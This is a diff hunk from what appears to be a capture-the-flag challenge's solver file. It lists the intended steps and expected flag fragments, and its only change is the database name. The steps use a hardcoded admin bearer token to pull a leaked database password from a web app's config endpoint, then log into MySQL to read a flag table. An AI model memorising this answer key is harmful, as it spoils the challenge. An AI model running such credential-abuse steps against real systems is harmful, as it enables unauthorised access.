@@ -24,7 +24,7 @@ solver:
     command: 'curl -s -H ''Authorization: Bearer SB_tk_4p1_v3rs10n'' http://{target.webapp}/api/v2/admin/config | grep -o ''St0n3br1dg3_DB#'''
     expect: St0n3br1dg3_DB#
   - name: Query MySQL for flag part 2
-    command: mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' stonebridge -N -e 'SELECT value FROM audit_flags LIMIT 1' 2>&1
+    command: mysql -h {target.dbserver} -u {cred.db.user} -p'{cred.db.pass}' trailline -N -e 'SELECT value FROM audit_flags LIMIT 1' 2>&1
     expect: l34k
   - name: Assemble and verify complete flag
     command: echo '{flag}'
